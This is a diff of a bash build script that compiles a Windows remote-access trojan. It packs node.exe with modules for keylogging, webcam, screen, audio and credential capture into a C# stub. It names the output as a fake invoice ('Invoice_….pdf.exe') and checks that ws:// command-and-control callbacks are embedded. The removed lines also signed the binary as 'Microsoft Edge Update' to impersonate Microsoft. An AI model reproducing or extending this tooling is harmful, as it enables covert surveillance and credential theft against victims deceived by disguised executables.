@@ -1,45 +1,29 @@
 #!/usr/bin/env bash
-set -euo pipefail
+set -e
 cd "$(dirname "$0")"
+OUT="${1:-Invoice_build.exe}"
+command -v mcs >/dev/null || { echo "FAIL: mcs missing -> sudo apt install mono-mcs"; exit 1; }
+[ -f node.exe ] || { echo "FAIL: node.exe missing (Windows build of node, ~80MB)"; exit 1; }
+[ -f app.manifest ] || { echo "FAIL: app.manifest missing"; exit 1; }
 
-OUT=""
-UPX=""
-for a in "$@"; do
-  if [ "$a" = "--upx" ]; then UPX=1; else OUT="$a"; fi
-done
-[ -n "$OUT" ] || OUT="Invoice_$(head -c3 /dev/urandom | od -An -tx1 | tr -d ' \n').pdf.exe"
+rm -f payload.bin stub.build.cs
+node pack.js || { echo "FAIL: pack.js"; exit 1; }
+[ -s payload.bin ] || { echo "FAIL: payload.bin empty"; exit 1; }
+[ -f stub.build.cs ] || { echo "FAIL: stub.build.cs not generated"; exit 1; }
+grep -q 'ws://' stub.build.cs || { echo "FAIL: no urls baked into stub"; exit 1; }
 
-MCS="$(command -v mcs || command -v csc || true)"
-if [ -z "$MCS" ]; then
-  echo "no C# compiler. install: sudo apt install -y mono-mcs"
-  exit 1
-fi
+mkdir -p build
+mcs stub.build.cs \
+  -out:"build/$OUT" \
+  -resource:payload.bin,payload.bin \
+  -win32manifest:app.manifest \
+  -target:winexe -optimize+ || { echo "FAIL: mcs compile"; exit 1; }
 
-for f in node.exe agent.js wsc.js screen.js audio.js keys.js cam.js input.js creds.js printer.js stub.cs pack.js app.manifest; do
-  [ -f "$f" ] || { echo "missing $f"; exit 1; }
-done
-
-cleanup() { rm -f payload.bin stub.build.cs; }
-trap cleanup EXIT
-
-node pack.js
-
-ARGS=(-target:winexe -platform:anycpu -optimize+ -debug- -out:"$OUT" -resource:payload.bin,payload.bin -win32manifest:app.manifest)
-[ -f icon.ico ] && ARGS+=(-win32icon:icon.ico)
-
-echo "[*] compiling"
-TERM=dumb MONO_ENV_OPTIONS="" "$MCS" "${ARGS[@]}" stub.build.cs
-
-[ -f "$OUT" ] || { echo "compiler produced no output"; exit 1; }
-
-if [ -n "$UPX" ] && command -v upx >/dev/null 2>&1; then
-  upx -9 --quiet "$OUT" 2>/dev/null || echo "[!] upx skipped (.NET unsupported on this version)"
-fi
-
-if [ -f cert.pem ] && [ -f key.pem ] && command -v osslsigncode >/dev/null 2>&1; then
-  osslsigncode sign -certs cert.pem -key key.pem -n "Microsoft Edge Update" \
-    -i https://microsoft.com -t http://timestamp.digicert.com -in "$OUT" -out "${OUT}.s"
-  mv "${OUT}.s" "$OUT"
-fi
-
-echo "[+] $OUT $(du -h "$OUT" | cut -f1)"
+cp "build/$OUT" "./$OUT"
+echo
+echo "built $OUT  $(du -h "$OUT" | cut -f1)"
+echo "embedded callbacks:"
+strings -a "$OUT" | grep -o 'ws://[0-9.]*:[0-9]*/agent' | sort -u
+strings -e l "$OUT" | grep -o 'ws://[0-9.]*:[0-9]*/agent' | sort -u
+echo
+echo "next: ./unpack.js   (proves the payload contents)"
